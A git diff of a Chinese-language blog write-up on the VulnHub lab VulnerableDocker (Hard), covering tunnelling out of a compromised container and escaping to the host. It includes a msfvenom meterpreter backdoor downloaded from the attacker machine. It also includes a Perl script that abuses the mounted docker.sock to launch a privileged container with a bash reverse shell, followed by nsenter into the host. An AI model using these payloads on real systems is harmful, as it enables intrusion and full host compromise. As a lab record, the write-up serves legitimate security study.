@@ -1,7 +1,9 @@
 +++
 date = '2026-12-12T22:06:16+08:00'
-draft = true
+draft = false
 title = '[VulnHub靶机]VulnerableDocker Hard渗透记录'
+tags = ['渗透','Vulnhub','Docker']
+categories = ["靶机渗透"]
 +++
 
 目标与Easy难度一致
@@ -191,6 +193,8 @@ www-data@8f4bca8ef241:/var/www/html$
 
 ## Docker逃逸
 
+### 内网探测
+
 查看当前ip
 
 ```shell
@@ -237,9 +241,6 @@ www-data@8f4bca8ef241:/$ for i in {1..65535}; do (echo < /dev/tcp/172.18.0.4/$i)
 
 ```shell
 www-data@8f4bca8ef241:/$ curl http://172.18.0.4:8022/
-  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current
-                                 Dload  Upload   Total   Spent    Left  Speed
-100  2103  100  2103    0     0  30130      0 --:--:-- --:--:-- --:--:-- 32859
 <!DOCTYPE html>                                                                                                                                                        
 <html style="height:100%; !important;">                                                                                                                                
 <head>                                                                                                                                                                 
@@ -248,4 +249,295 @@ www-data@8f4bca8ef241:/$ curl http://172.18.0.4:8022/
   <script src="/js/term.js"></script>                                                                                                                                  
   <link rel="stylesheet" href="/css/term.css" type="text/css" />             
 </head>
+```
+
+### SSH隧道搭建
+
+在靶机上下载OpenSSH-Client客户端, 版本openssh-client_6.7p1-5+deb8u8_amd64.deb, 用于搭建隧道
+
+```shell
+www-data@8f4bca8ef241:/tmp$ curl -O https://archive.debian.org/debian-security/pool/updates/main/o/openssh/openssh-client_6.7p1-5+deb8u8_amd64.deb
+www-data@8f4bca8ef241:/tmp$ dpkg-deb -x openssh-client_6.7p1-5+deb8u8_amd64.deb openssh_extract
+```
+
+生成密钥
+
+```shell
+www-data@8f4bca8ef241:/tmp$ cd openssh_extract/usr/bin
+www-data@8f4bca8ef241:/tmp/openssh_extract/usr/bin$ ./ssh-keygen -t rsa -b 2048 -N '' -f id_rsa
+www-data@8f4bca8ef241:/tmp/openssh_extract/usr/bin$ cat id_rsa.pub
+ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDSeIRyu0IEUm1STY3OM09+hth2epKpXlveAx5rUFf9C3J2N8jfCNA9CQ8PJHbAPya7/jNe+vwGElxCHrkpkBmgJ+d+sT1TL+3UZ30ZY51cwWk9nk5pUK+Zi4ZIfxStLbmPrlM0S/+ED7okyCUX6BQ6kiJJzkdLLMmS5Udd4o9hRC/5Xmndwbteg9aUWimQPjGHHVjncaAsRjL/knTX5AFDQ4oN0oD64ni3762a2fY+WgZMwbZwhadPfs6XAKsrjzM4bNs/P05k0c2FGBcXcq62JIvbyPbmorAaEYlMWE2tDvsJyxO0wktOBiwyAN5FuikEty/q+m6NKW7RwpP7FEob www-data@8f4bca8ef241
+```
+
+把公钥放到攻击机~/.ssh/目录的authorized_keys中并启动ssh服务
+
+```shell
+┌──(kali㉿kali)-[~/.ssh]
+└─$ echo 'ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDSeIRyu0IEUm1STY3OM09+hth2epKpXlveAx5rUFf9C3J2N8jfCNA9CQ8PJHbAPya7/jNe+vwGElxCHrkpkBmgJ+d+sT1TL+3UZ30ZY51cwWk9nk5pUK+Zi4ZIfxStLbmPrlM0S/+ED7okyCUX6BQ6kiJJzkdLLMmS5Udd4o9hRC/5Xmndwbteg9aUWimQPjGHHVjncaAsRjL/knTX5AFDQ4oN0oD64ni3762a2fY+WgZMwbZwhadPfs6XAKsrjzM4bNs/P05k0c2FGBcXcq62JIvbyPbmorAaEYlMWE2tDvsJyxO0wktOBiwyAN5FuikEty/q+m6NKW7RwpP7FEob www-data@8f4bca8ef241' > authorized_keys
+
+┌──(kali㉿kali)-[~/.ssh]
+└─$ sudo systemctl start ssh
+```
+
+尝试连接
+
+```shell
+./ssh -i id_rsa -T -N -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ExitOnForwardFailure=yes -R 127.0.0.2:18022:172.18.0.4:8022
+Could not create directory '/var/www/.ssh'.
+Warning: Permanently added '10.10.10.3' (ECDSA) to the list of known hosts.
+Permission denied, please try again.
+Permission denied, please try again.
+Permission denied (publickey,password).
+```
+
+根据攻击机端的日志, 可知是因为SSHClient过旧, 使用的加密算法被攻击机拒绝了
+
+```text
+userauth_pubkey: signature algorithm ssh-rsa not in PubkeyAcceptedAlgorithms [preauth]
+```
+
+解决方法是改用 Ed25519 密钥
+
+```shell
+www-data@8f4bca8ef241:/tmp/openssh_extract/usr/bin$ ./ssh-keygen -t ed25519 -N '' -f ./id_ed25519
+
+www-data@8f4bca8ef241:/tmp/openssh_extract/usr/bin$ cat id_ed25519.pub
+ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAILdNj6ZppspWLmsSKt/J4lc5WtvXHXLhenVRjbIep11x www-data@8f4bca8ef241
+
+┌──(kali㉿kali)-[~/.ssh]
+└─$ echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAILdNj6ZppspWLmsSKt/J4lc5WtvXHXLhenVRjbIep11x www-data@8f4bca8ef241' >> authorized_keys 
+                                                                                                                                                                                          
+┌──(kali㉿kali)-[~/.ssh]
+└─$ sudo systemctl restart ssh
+
+www-data@8f4bca8ef241:/tmp/openssh_extract/usr/bin$ ./ssh -i id_ed25519 -T -N -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ExitOnForwardFailure=yes -R 127.0.0.1:18022:172.18.0.4:8022 kali@10.10.10.3
+```
+
+这么做虽然可以成功, 但经过测试发现一段时间后连接就会断开, 而且8022端口会关闭, 只有重启靶机才能恢复, 所以改用MSF的portfwd模块  
+生成一个backdoor
+
+```shell
+msfvenom -p linux/x64/meterpreter/reverse_tcp lhost=10.10.10.3 lport=6767 -f elf -o backdoor.elf
+```
+
+使用攻击机启动简易服务器
+
+```shell
+python3 -m http.server
+```
+
+靶机用curl下载后门
+
+```shell
+www-data@8f4bca8ef241:/tmp$ curl -O http://10.10.10.3:8000/backdoor.elf
+```
+
+攻击机启动msf的multi/handler监听6767端口
+
+```shell
+msf > use multi/handler
+[*] Using configured payload generic/shell_reverse_tcp
+msf exploit(multi/handler) > set LHOST eth0
+LHOST => 10.10.10.3
+msf exploit(multi/handler) > set LPORT 6767
+LPORT => 6767
+msf exploit(multi/handler) > set payload linux/x64/meterpreter/reverse_tcp 
+payload => linux/x64/meterpreter/reverse_tcp
+msf exploit(multi/handler) > run
+[*] Started reverse TCP handler on 10.10.10.3:6767
+```
+
+靶机上运行backdoor.elf, 即可获得meterpreter会话
+
+```shell
+www-data@8f4bca8ef241:/tmp$ chmod +x backdoor.elf
+www-data@8f4bca8ef241:/tmp$ ./backdoor.elf
+```
+
+```shell
+[*] Sending stage (3106788 bytes) to 10.10.10.35
+[*] Meterpreter session 1 opened (10.10.10.3:6767 -> 10.10.10.35:45297) at 2026-12-14 20:46:42 +0800
+
+meterpreter >
+```
+
+使用portfwd转发端口
+
+```shell
+meterpreter > portfwd add -l 18022 -p 8022 -r 172.18.0.4
+[*] Forward TCP relay created: (local) :18022 -> (remote) 172.18.0.4:8022
+```
+
+### DockerSocket利用
+
+现在访问`http://127.0.0.1:18022/`就能看到DockerSSH界面, 且当前容器名称为content_db_1
+
+![](https://cdn.jsdelivr.net/gh/Pieyue/blog_images@main/%E9%9D%B6%E6%9C%BA/VulnerableDocker-Hard/DockerSSH.png)
+
+查看ip和whoami, 发现我们现在在容器172.18.0.2中, 并且有root权限
+
+```shell
+/ $ ip -br -4 a                                                                                                                                                                     
+Option "-br" is unknown, try "ip -help".                                                                                                                                            
+/ $ ip a; whoami                                                                                                                                                                    
+1: lo: <LOOPBACK,UP,LOWER_UP> mtu 65536 qdisc noqueue state UNKNOWN group default                                                                                                   
+    link/loopback 00:00:00:00:00:00 brd 00:00:00:00:00:00                                                                                                                           
+    inet 127.0.0.1/8 scope host lo                                                                                                                                                  
+       valid_lft forever preferred_lft forever                                                                                                                                      
+7: eth0: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue state UP group default                                                                                            
+    link/ether 02:42:ac:12:00:03 brd ff:ff:ff:ff:ff:ff                                                                                                                              
+    inet 172.18.0.3/16 scope global eth0                                                                                                                                            
+       valid_lft forever preferred_lft forever                                                                                                                                      
+root
+```
+
+查看/run目录, 发现docker.socket
+
+> docker.sock 是 Docker 守护进程（Docker daemon）默认监听的 Unix 套接字文件，它是 Docker 客户端（如 docker 命令行）与 Docker 引擎通信的主要入口  
+> 当你执行 docker run、docker ps 等命令时，CLI 客户端实际上是通过这个套接字文件向后台的 Docker 守护进程发送 API 请求。默认路径通常为 /var/run/docker.sock  
+> 挂载 docker.sock 进容器等同于赋予该容器宿主机 root 权限
+
+```shell
+/ $ ls -lah /run                                                                                                                                                                    
+total 16K                                                                                                                                                                           
+drwxr-xr-x  5 root  root  4.0K Aug 22  2017 .                                                                                                                                       
+drwxr-xr-x 53 root  root  4.0K Aug 22  2017 ..                                                                                                                                      
+srw-rw----  1 root  mysql    0 Dec 14  2026 docker.sock                                                                                                                             
+drwxrwxrwt  2 root  root  4.0K Jul 23  2017 lock                                                                                                                                    
+drwxrwxrwx  2 mysql mysql 4.0K Dec 14  2026 mysqld                                                                                                                                  
+-rw-rw-r--  1 root  utmp     0 Jul 23  2017 utmp
+```
+
+容器中没有curl和docker, 我尝试过下面的思路, 都失败了
+
+- apt安装 → 无法定位软件包
+- 伪设备传输二进制文件 → 缺少so库
+
+当然可以尝试换源/补全so库, 但我发现靶机有perl, 直接用它发送HTTP请求到Docker API或许更加简单
+
+使用perl发送HTTP请求, 创建具有宿主机 PID Namespace 和高权限的容器, 并挂载宿主机文件系统到/hostOS, 容器启动后执行bash命令反弹shell到攻击机的1145端口上
+
+```perl
+#!/usr/bin/perl
+use strict;
+use warnings;
+use IO::Socket::UNIX;
+use JSON::PP;
+
+my $sock_path = '/run/docker.sock';
+my $json = JSON::PP->new->utf8;
+
+# ---------- 构造 create 请求体 ----------
+my $body = $json->encode({
+    Image => 'wordpress',
+    Cmd   => ['/bin/bash', '-c',
+              '/bin/bash -i >&/dev/tcp/10.10.10.3/1145 0>&1'],
+    HostConfig => {
+        Privileged  => JSON::PP::true,
+        PidMode     => 'host',
+        NetworkMode => 'host',
+        IpcMode     => 'host',
+        UTSMode     => 'host',
+        Binds       => ['/:/hostOS'],
+        AutoRemove  => JSON::PP::true,
+    },
+});
+
+# ---------- 发送原始 HTTP 请求 ----------
+sub http_req {
+    my ($method, $path, $payload) = @_;
+    $payload = '' unless defined $payload;
+
+    my $sock = IO::Socket::UNIX->new(
+        Type => SOCK_STREAM,
+        Peer => $sock_path,
+    ) or die "connect $sock_path: $!\n";
+
+    my $req = "$method $path HTTP/1.1\r\n"
+            . "Host: localhost\r\n"
+            . "Content-Type: application/json\r\n"
+            . "Content-Length: " . length($payload) . "\r\n"
+            . "Connection: close\r\n"
+            . "\r\n"
+            . $payload;
+
+    print $sock $req or die "write: $!\n";
+
+    local $/;                       # slurp
+    my $raw = <$sock>;
+    close $sock;
+
+    my ($hdr, $b) = split /\r\n\r\n/, $raw, 2;
+    return ($hdr, $b // '');
+}
+
+# ---------- 1) 创建容器 ----------
+my ($hdr, $resp) = http_req('POST', '/containers/create', $body);
+print "=== create ===\n$hdr\n$resp\n";
+
+my $data = $json->decode($resp);
+my $id = $data->{Id} or die "no Id returned: $resp\n";
+
+# ---------- 2) 启动容器 ----------
+my ($hdr2, $resp2) = http_req('POST', "/containers/$id/start");
+print "=== start ===\n$hdr2\n$resp2\n";
+```
+
+攻击机开启监听, 在靶机上用perl运行这个脚本, 即可拿到反弹shell
+
+```shell
+┌──(kali㉿kali)-[~/VulnerableDocker-Hard]
+└─$ rlwrap -cAr nc -lvnp 1145
+listening on [any] 1145 ...
+connect to [10.10.10.3] from (UNKNOWN) [10.10.10.35] 46351
+bash: cannot set terminal process group (1784): Inappropriate ioctl for device
+bash: no job control in this shell
+root@vulndocker:/var/www/html# 
+```
+
+进入宿主机环境
+
+```shell
+root@vulndocker:/# nsenter -t 1 -u -i -n -p -r -w /bin/bash
+nsenter -t 1 -u -i -n -p -r -w /bin/bash
+id
+uid=0(root) gid=0(root) groups=0(root)
+tty
+not a tty
+```
+
+终端升级
+
+```shell
+which python
+/usr/bin/python
+python -c "import pty;pty.spawn('/bin/bash')"
+root@vulndocker:/# tty
+/dev/pts/0
+```
+
+读取flag3
+
+```shell
+root@vulndocker:/# ls -a
+ls -a
+.    boot  flag_3      lib         media  proc  sbin  tmp  vmlinuz
+..   dev   home        lib64       mnt    root  srv   usr
+bin  etc   initrd.img  lost+found  opt    run   sys   var
+root@vulndocker:/# cat flag_3
+cat flag_3
+d867a73c70770e73b65e6949dd074285dfdee80a8db333a7528390f6
+
+Awesome so you reached host
+
+Well done
+
+Now the bigger challenge try to understand and fix the bugs.
+
+If you want more attack targets look at the shadow file and try cracking passwords :P
+
+Thanks for playing the challenges we hope you enjoyed all levels
+
+You can send your suggestions bricks bats criticism or appreciations 
+on vulndocker@notsosecure.com
 ```
